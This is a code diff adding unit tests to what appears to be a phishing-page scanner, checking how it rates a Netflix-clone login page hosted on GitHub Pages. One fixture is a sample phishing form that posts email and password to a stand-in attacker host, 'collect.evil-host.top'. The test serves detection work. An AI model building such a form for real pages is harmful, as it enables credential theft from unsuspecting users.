@@ -187,3 +187,32 @@ class RedirectToLoginNote(unittest.TestCase):
         with mock.patch.object(content, "fetch_resilient", return_value=fake), mock.patch.object(content, "is_internal_host", return_value=False):
             r = content.analyze("https://app.example.org/private/1", find)
         self.assertIn("redirected_to_login", [e["type"] for e in r.get("evidence", [])])
+
+
+class SharedPlatformDangerNeedsHardEvidence(unittest.TestCase):
+    PAD = "<p>" + "Lorem ipsum dolor sit amet consectetur adipiscing elit sed do eiusmod. " * 14 + "</p>"
+
+    def _scan(self, url, body):
+        from unittest import mock
+        os.environ.setdefault("HYPER_NO_DB", "1")
+        import sys
+        sys.path.insert(0, os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "ml"))
+        import pipeline as P
+        from hyper.analysis import content, url_layer, assess
+        html = f"<html><head><title>x</title></head><body>{body}{self.PAD}</body></html>"
+        find, _ = P.make_domain_finder()
+        with mock.patch.object(content, "fetch_resilient", return_value=(url, 200, html, [url], "direct", None)), \
+                mock.patch.object(content, "is_internal_host", return_value=False):
+            c = content.analyze(url, find)
+        return assess.assess({"url": url_layer.analyze(url), "content": c})
+
+    def test_brand_clone_project_on_github_pages_is_suspicious_not_dangerous(self):
+        r = self._scan("https://someone.github.io/netflixclone/",
+                       "<h1>Netflix clone</h1><form action='/signin' method='post'><input name=e><input type=password name=p></form>")
+        self.assertEqual(r["level"], "Suspicious")
+        self.assertLessEqual(r["score"], 74)
+
+    def test_form_posting_elsewhere_on_platform_stays_dangerous(self):
+        r = self._scan("https://someone.github.io/netflixclone/",
+                       "<h1>Netflix</h1><form action='https://collect.evil-host.top/p.php' method='post'><input name=e><input type=password name=p></form>")
+        self.assertEqual(r["level"], "Dangerous")
